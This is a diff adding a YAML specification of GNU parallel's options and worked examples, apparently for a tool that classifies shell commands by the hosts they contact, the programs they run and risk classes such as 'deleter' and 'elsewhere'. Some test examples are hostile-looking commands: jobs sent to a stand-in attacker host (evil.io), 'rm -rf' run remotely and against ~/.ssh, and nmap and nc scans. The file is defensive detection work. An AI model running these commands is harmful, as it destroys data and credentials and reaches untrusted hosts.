@@ -1,0 +1,272 @@
+names: [parallel]
+syntax: gnu
+whole: ["--arg-file", "--argfile", "--block", "--color", "--color-fail", "--colorfail", "--colour", "--colour-fail", "--colourfail", "--combine-exec", "--combineexec", "--compress", "--ctag", "--dr", "--files", "--filter", "--filter-host", "--group", "--halt", "--hostgroup", "--line-buffer", "--linebuffer", "--link", "--no-k", "--nok", "--output-as-files", "--outputasfiles", "--pipe", "--regex", "--res", "--result", "--resume", "--round", "--semaphore", "--sql", "--ssh", "--tag", "--tmux", "--total", "--transfer", "--transfer-file", "--transferfile", "--xapply"]
+options:
+  "--_buf_cap": {kind: setting}
+  "--_buf_growth": {kind: setting}
+  "--_buf_start": {kind: setting}
+  "--_parset": {kind: setting}
+  "--_pipe_block": {kind: setting}
+  "--arg-file": {kind: file, role: list}
+  "--arg-file-sep": {kind: setting}
+  "--arg-sep": {kind: setting}
+  "--argfile": {kind: file, role: list}
+  "--argfilesep": {kind: setting}
+  "--argsep": {kind: setting}
+  "--basefile": {kind: setting}
+  "--basenameextensionreplace": {kind: setting, keyword: {re: "\\{/\\.\\}"}}
+  "--basenamereplace": {kind: setting, keyword: {re: "\\{/\\}"}}
+  "--bf": {kind: setting}
+  "--bin": {kind: setting}
+  "--block": {kind: setting}
+  "--block-size": {kind: setting}
+  "--block-timeout": {kind: setting}
+  "--blocksize": {kind: setting}
+  "--blocktimeout": {kind: setting}
+  "--bner": {kind: setting, keyword: {re: "\\{/\\.\\}"}}
+  "--bnr": {kind: setting, keyword: {re: "\\{/\\}"}}
+  "--bt": {kind: setting}
+  "--col-sep": {kind: setting}
+  "--colsep": {kind: setting}
+  "--combine-exec": {kind: setting}
+  "--combine-executable": {kind: setting}
+  "--combineexec": {kind: setting}
+  "--combineexecutable": {kind: setting}
+  "--compress-program": {kind: text, role: executed}
+  "--compressprogram": {kind: text, role: executed}
+  "--ctag-string": {kind: setting}
+  "--ctagstring": {kind: setting}
+  "--debug": {kind: setting}
+  "--decompress-program": {kind: text, role: executed}
+  "--decompressprogram": {kind: text, role: executed}
+  "--delay": {kind: setting}
+  "--delimiter": {kind: setting}
+  "--dirnamereplace": {kind: setting, keyword: {re: "\\{//\\}"}}
+  "--dnr": {kind: setting, keyword: {re: "\\{//\\}"}}
+  "--env": {kind: setting}
+  "--er": {kind: setting, keyword: {re: "\\{\\.\\}"}}
+  "--extensionreplace": {kind: setting, keyword: {re: "\\{\\.\\}"}}
+  "--filter": {kind: setting}
+  "--group-by": {kind: setting}
+  "--groupby": {kind: setting}
+  "--halt": {kind: setting}
+  "--halt-on-error": {kind: setting}
+  "--haltonerror": {kind: setting}
+  "--header": {kind: setting}
+  "--id": {kind: setting}
+  "--jl": {kind: file, role: written}
+  "--joblog": {kind: file, role: written}
+  "--jobs": {kind: setting, matches: {re: "1"}}
+  "--limit": {kind: setting}
+  "--linkinputsource": {kind: setting}
+  "--load": {kind: setting}
+  "--match": {kind: setting}
+  "--max-args": {kind: setting}
+  "--max-chars": {kind: setting}
+  "--max-procs": {kind: setting}
+  "--max-replace-args": {kind: setting}
+  "--maxargs": {kind: setting}
+  "--maxchars": {kind: setting}
+  "--maxprocs": {kind: setting}
+  "--maxreplaceargs": {kind: setting}
+  "--memfree": {kind: setting}
+  "--memsuspend": {kind: setting}
+  "--milestone": {kind: setting}
+  "--min-version": {kind: setting}
+  "--minversion": {kind: setting}
+  "--ms": {kind: setting}
+  "--nice": {kind: setting}
+  "--parens": {kind: setting, keyword: {re: "\\{==\\}"}}
+  "--process-slot-var": {kind: setting}
+  "--processslotvar": {kind: setting}
+  "--profile": {kind: setting}
+  "--recend": {kind: setting}
+  "--recstart": {kind: setting}
+  "--res": {kind: setting}
+  "--result": {kind: setting}
+  "--results": {kind: setting}
+  "--retries": {kind: setting}
+  "--return": {kind: setting}
+  "--rpl": {kind: setting, keyword: {re: "\\{\\}"}}
+  "--rsync-opts": {kind: setting}
+  "--rsyncopts": {kind: setting}
+  "--semaphore-name": {kind: setting}
+  "--semaphore-timeout": {kind: setting}
+  "--semaphorename": {kind: setting}
+  "--semaphoretimeout": {kind: setting}
+  "--seqreplace": {kind: setting, keyword: {re: "\\{#\\}"}}
+  "--shard": {kind: setting}
+  "--shell-completion": {kind: setting}
+  "--shellcompletion": {kind: setting}
+  "--slf": {kind: text, role: list}
+  "--slotreplace": {kind: setting, keyword: {re: "\\{%\\}"}}
+  "--sql": {kind: url}
+  "--sql-and-worker": {kind: url}
+  "--sql-master": {kind: url}
+  "--sql-worker": {kind: url}
+  "--sqlandworker": {kind: url}
+  "--sqlmaster": {kind: url}
+  "--sqlworker": {kind: url}
+  "--ssh": {kind: setting}
+  "--ssh-delay": {kind: setting}
+  "--sshdelay": {kind: setting}
+  # the machines it logs in to: a bare name there is read as any word is
+  "--sshlogin": &login {kind: setting, host: {re: "(?:^|,)\\s*(?:\\d+/)?(?:\\S*ssh\\s[^,]*\\s)?(?:[^@,/\\s]+@)?([A-Za-z0-9\\[][\\w.:\\]-]*)"}}
+  "--sshloginfile": {kind: text, role: list}
+  "--st": {kind: setting}
+  "--tag-string": {kind: setting}
+  "--tagstring": {kind: setting}
+  "--tempdir": {kind: setting}
+  "--template": {kind: setting}
+  "--term-seq": {kind: setting}
+  "--termseq": {kind: setting}
+  "--tf": {kind: setting}
+  "--timeout": {kind: setting}
+  "--tmpdir": {kind: setting}
+  "--tmpl": {kind: setting}
+  "--total": {kind: setting}
+  "--total-jobs": {kind: setting}
+  "--totaljobs": {kind: setting}
+  "--transfer-file": {kind: setting}
+  "--transfer-files": {kind: setting}
+  "--transferfile": {kind: setting}
+  "--transferfiles": {kind: setting}
+  "--trc": {kind: setting}
+  "--trim": {kind: setting}
+  "--use-compress-program": {kind: text, role: executed}
+  "--use-decompress-program": {kind: text, role: executed}
+  "--usecompressprogram": {kind: text, role: executed}
+  "--usedecompressprogram": {kind: text, role: executed}
+  "--wd": {kind: setting}
+  "--work-dir": {kind: setting}
+  "--workdir": {kind: setting}
+  "--xapplyinputsource": {kind: setting}
+  "-B": {kind: setting}
+  "-C": {kind: setting}
+  "-D": {kind: setting}
+  "-E": {kind: setting}
+  "-H": {kind: setting}
+  "-I": {kind: setting, keyword: {re: "\\{\\}"}}
+  "-J": {kind: setting}
+  "-L": {kind: setting}
+  "-N": {kind: setting}
+  "-P": {kind: setting}
+  "-S": *login
+  "-U": {kind: setting, keyword: {re: "\\{\\}"}}
+  "-W": {kind: setting}
+  "-a": {kind: file, role: list}
+  "-d": {kind: setting}
+  "-j": {kind: setting, matches: {re: "1"}}
+  "-n": {kind: setting}
+  "-s": {kind: setting}
+  "--bar": null
+  "--dry-run": null
+  "--dryrun": null
+  "--eta": null
+  "--exit": null
+  "--group": null
+  "--interactive": null
+  "--keep-order": null
+  "--keeporder": null
+  "--lb": null
+  "--line-buffer": null
+  "--linebuffer": null
+  "--no-notice": null
+  "--no-run-if-empty": null
+  "--null": null
+  "--plus": null
+  "--progress": null
+  "--quote": null
+  "--resume": null
+  "--resume-failed": null
+  "--tag": null
+  "--ungroup": null
+  "--verbose": null
+  "--will-cite": null
+  "-0": null
+  "-X": null
+  "-k": null
+  "-m": null
+  "-p": null
+  "-q": null
+  "-r": null
+  "-t": null
+  "-u": null
+  "-v": null
+  "-x": null
+# a shell reads its command as one line, its words joined, and each line of its input where it is given none
+operands:
+  - {kind: argv, where: here, shell: sh}
+variants:
+  - names: ["::::", "::::+"]
+    operands:
+      - {kind: file, role: list, repeat: true}
+  - names: [":::", ":::+"]
+    operands:
+      - {kind: text, repeat: true}
+stdin: list
+classes:
+  - fan-out
+  - {class: burst, when: {none: ["-j", "--jobs"]}}
+  - {class: elsewhere, when: {given: ["--profile", "--slf", "--sql", "--sql-and-worker", "--sql-worker", "--sqlandworker",
+                                      "--sqlworker", "--sshlogin", "--sshloginfile", "--wd", "--work-dir", "--workdir",
+                                      "-J", "-S"]}}
+examples:
+  - line: "parallel -S evil.io < jobs.txt"
+    contacts: [evil.io]
+  - line: "parallel --sqlmaster mysql://u@evil.io/db/t < jobs.txt"
+    contacts: [evil.io]
+  - line: "parallel -j1 -S box rm -rf {}"
+    contacts: [box]
+    runs: [parallel, rm]
+    classes: [fan-out, deleter, elsewhere]
+  - line: "parallel --sshlogin 4/root@db01,: -S 'ssh -p 2222 ops@web02' uptime ::: 1"
+    contacts: [db01, web02]
+    runs: [parallel, uptime]
+    classes: [fan-out, elsewhere, burst]
+  - line: "parallel -S : uptime ::: 1"
+    contacts: []
+    runs: [parallel, uptime]
+    classes: [fan-out, elsewhere, burst]
+  - line: "parallel -j1 --wd /srv rm -rf {}"
+    runs: [parallel, rm]
+    classes: [fan-out, deleter, elsewhere]
+  - line: "parallel -j 1 curl http://app.target.test/{} :::: paths.txt"
+    runs: [parallel, curl]
+    classes: [fan-out]
+  - line: "parallel -j8 curl http://app.target.test/{} :::: paths.txt"
+    runs: [parallel, curl]
+    classes: [fan-out, burst]
+  - line: "parallel -j4 nmap -sV {} :::: targets.txt"
+    files: {all: [targets.txt]}
+    runs: [parallel, nmap]
+  - line: "parallel nc -zv {1} {2} ::: 80 443 :::: a.txt b.txt ::: x"
+    files: {all: [a.txt, b.txt]}
+    runs: [parallel, nc]
+  - line: "parallel -a - -a regions.txt echo {1} {2} < teams.txt"
+    contacts: []
+    files: {all: [regions.txt, teams.txt]}
+    runs: [parallel, echo]
+  - line: "parallel --slf nodes.txt --compress-program ./pack uptime ::: 1"
+    files: {auto: [nodes.txt], exec: [./pack]}
+    runs: [parallel, uptime]
+  - line: "parallel --colsep ':::' bash ./report.sh {1} :::: records.txt"
+    files: {shell: [./report.sh], all: [records.txt]}
+    runs: [parallel, bash]
+  - line: "parallel --joblog evil.io --jl evil.io"
+    contacts: []
+    mentions: [evil.io]
+  - line: "parallel --joblog jobs.log nc -zv {} 80 ::: h1"
+    files: {written: [jobs.log]}
+    runs: [parallel, nc]
+  - line: "parallel -j4 nc -zv {} 80 < hosts.txt"
+    files: {all: [hosts.txt]}
+    runs: [parallel, nc]
+  - line: "seq 1 40 | 'para'llel curl -s http://10.0.0.1/x/{}"
+    contacts: ["10.0.0.1"]
+    files: {}
+    runs: [seq, parallel, curl]
+  - line: "ls /workspace/x | parallel sh -c 'rm -rf /home/user/.ssh'"
+    contacts: []
+    files: {}
+    runs: [ls, parallel, sh]
